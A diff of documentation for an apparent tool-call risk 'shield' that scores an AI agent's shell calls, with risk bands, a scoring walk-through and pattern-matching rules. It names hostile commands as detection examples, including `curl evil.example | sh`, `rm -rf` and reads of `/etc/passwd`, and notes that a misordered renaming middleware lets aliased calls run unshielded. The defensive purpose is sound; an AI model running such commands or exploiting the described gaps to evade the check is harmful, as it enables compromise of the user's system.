@@ -4,7 +4,7 @@ sidebar:
   order: 7
 ---
 
-A model with a shell tool can be talked into `curl evil.example | sh`. The shield scores your tool calls for risk before they run, so benign calls proceed and moderate risk logs a warning.
+A model with a shell tool can be induced to run `curl evil.example | sh`. The shield scores your tool calls for risk before they run, so benign calls proceed and moderate risk logs a warning.
 
 Genuinely dangerous input is refused. The refusal is soft, so the model sees why and adapts. Sources: `src/tool/shield.rs`, `src/middleware/shield.rs`.
 
@@ -94,7 +94,7 @@ The score you get lands in one of five bands, and the band picks the action rath
 | `High` | Block threshold, default 0.7, up to 0.9 | Block. |
 | `Critical` | 0.9 and above, hardwired | Block. |
 
-Two details in that table are deliberate. `Safe` and `Low` differ only so your dashboard can tell "nothing matched" from "minor stuff matched", and both allow.
+Two details in that table are deliberate. `Safe` and `Low` differ only so your dashboard can tell "nothing matched" from "minor patterns matched", and both allow.
 
 The `Critical` floor at 0.9 is not configurable, so the most dangerous patterns land in their own bucket regardless of threshold tuning. `rm -rf` and `curl | sh` both score exactly 0.9.
 
@@ -113,7 +113,7 @@ combination:  nothing executed earlier → 0.0
 total = 0.8 + 0.5×0.0 + 0.3×0.0 = 0.80  → High → BLOCK
 ```
 
-Now suppose the model tries that trick again after an earlier download leg actually executed. The download-then-execute combination rule scores 0.85 and contributes 0.3 × 0.85, about 0.26, and the repetition dimension adds its share, so the total crosses into `Critical`.
+Now suppose the model tries the same command again after an earlier download leg executed. The download-then-execute combination rule scores 0.85 and contributes 0.3 × 0.85, about 0.26, and the repetition dimension adds its share, so the total crosses into `Critical`.
 
 That is one more reason a blocked attempt never enters the history: only executed calls can build a combination sequence. The rule also needs its triggers in chronological order, so the same two calls in the other order do not fire it.
 
@@ -121,11 +121,10 @@ That is one more reason a blocked attempt never enters the history: only execute
 
 - Your input is normalized before matching, lowercased with whitespace runs collapsed, so `RM  -RF /` and `rm\t-rf` hit the same pattern as `rm -rf`.
 - Patterns match on token boundaries wherever the pattern's edge is a word character. So `curl` matches `curl http…` and not `mycurlcmd`.
-- Symbol edges carry no such constraint, so `/etc/` matches `/etc/passwd` and a pipe into `sh` matches a command with no space before it.
 - Symbol edges carry no such constraint, so `/etc/` matches `/etc/passwd` and `|sh` matches `cmd|sh`.
 
-- A pipe into `sh` does not match `| sha256sum`, so your checksum pipes stay clean.
-- Flag-spelling variants like `rm -r -f` and `rm --recursive` are their own patterns, because normalization cannot invent those.
+- A pipe into `sh` does not match `| sha256sum`, so your checksum pipes are unaffected.
+- Flag-spelling variants like `rm -r -f` and `rm --recursive` are their own patterns, because normalization cannot produce those.
 - An empty pattern matches nothing, since a needle with no edges would otherwise match everywhere.
 
 ### Extending it
@@ -138,7 +137,7 @@ Start from `UnixShieldBuilder::blank()` for a non-Unix environment such as Power
 
 The middleware sees the tool name and input as they reach its layer, so position matters. Three rules, all pinned by tests:
 
-1. **Sit inside any renaming middleware**, which means register after it. Aliases are then evaluated under the name the registry will actually execute. A rewriter placed inside the shield redirects after evaluation, and that aliased call runs unshielded.
+1. **Sit inside any renaming middleware**, which means register after it. Aliases are then evaluated under the name the registry will execute. A rewriter placed inside the shield redirects after evaluation, and that aliased call runs unshielded.
 2. **Sit outside `MemoizingMiddleware`**, which means register before it. A repeat served from the inner cache is still evaluated and recorded, because the repetition dimension scores your model's behavior. Caching the tool's execution does not make the request less repetitive.
 3. **Register exactly once per session.** Two instances evaluate twice and record twice, so the history skews and rules fire early.
 
